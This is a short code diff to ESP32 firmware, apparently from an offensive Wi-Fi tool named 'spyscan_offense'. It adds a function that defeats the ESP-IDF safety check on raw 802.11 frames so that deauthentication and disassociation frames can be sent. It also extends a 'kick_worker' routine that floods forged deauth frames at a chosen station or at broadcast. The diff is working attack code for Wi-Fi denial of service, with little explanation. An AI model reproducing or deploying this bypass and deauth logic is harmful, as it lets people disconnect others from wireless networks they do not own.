@@ -18,6 +18,16 @@
 #include "freertos/task.h"
 
 #include "spyscan_offense.h"
+
+/* Bypass ESP-IDF Wi-Fi raw 802.11 TX frame type filter so deauth (0xC0)
+ * and disassoc (0xA0) frames can be transmitted in M11/M13/M24/M27. */
+int __wrap_ieee80211_raw_frame_sanity_check(int32_t arg, int32_t arg2,
+                                            int32_t arg3) {
+  (void)arg;
+  (void)arg2;
+  (void)arg3;
+  return 0;
+}
 #include "spyscan_out.h"
 
 static const char *TAG = "off";
@@ -122,6 +132,15 @@ static void kick_worker(void *arg) {
     off_suppress((uint32_t)job.count * 4 + 60);
 
     const uint8_t *da = job.all ? bcast : job.sta;
+
+    wifi_mode_t wmode = WIFI_MODE_NULL;
+    uint8_t ap_mac[6] = {0};
+    if (esp_wifi_get_mode(&wmode) == ESP_OK &&
+        (wmode == WIFI_MODE_AP || wmode == WIFI_MODE_APSTA) &&
+        esp_wifi_get_mac(WIFI_IF_AP, ap_mac) == ESP_OK &&
+        memcmp(job.bssid, ap_mac, 6) == 0) {
+      esp_wifi_deauth_sta(0);
+    }
 
     for (uint16_t i = 0; i < job.count; i++) {
       build_kick(f, FC_DEAUTH, da, job.bssid, job.bssid, job.reason);
